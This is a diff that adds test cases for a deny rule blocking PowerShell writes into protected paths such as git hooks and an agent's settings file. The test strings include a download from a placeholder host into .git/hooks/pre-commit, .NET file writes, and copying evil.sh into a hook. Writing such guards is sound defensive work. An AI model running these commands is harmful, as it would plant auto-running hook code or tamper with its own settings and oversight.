@@ -17,6 +17,13 @@ describe('PowerShell write forms', () => {
     expect(isDenied("Set-Content -Value x -Path '$env:USERPROFILE\\My Dir\\..\\.claude\\settings.json'")).toBe(true);
   });
 
+  it('denies .NET file writes, -OutFile downloads and the clc and si aliases into a protected path', () => {
+    expect(isDenied("[IO.File]::WriteAllText('.git/hooks/pre-commit','x')")).toBe(true);
+    expect(isDenied('Invoke-WebRequest https://example.invalid/x -OutFile .git\\hooks\\pre-commit')).toBe(true);
+    expect(isDenied('clc .git\\hooks\\pre-commit')).toBe(true);
+    expect(isDenied('si .git\\hooks\\pre-commit x')).toBe(true);
+  });
+
   it('denies a protected path given as the value of a -Name:value parameter', () => {
     expect(isDenied('Set-Content -Path:.git\\hooks\\pre-commit -Value x')).toBe(true);
     expect(isDenied('Copy-Item evil.sh -Destination:.git\\hooks\\pre-commit')).toBe(true);
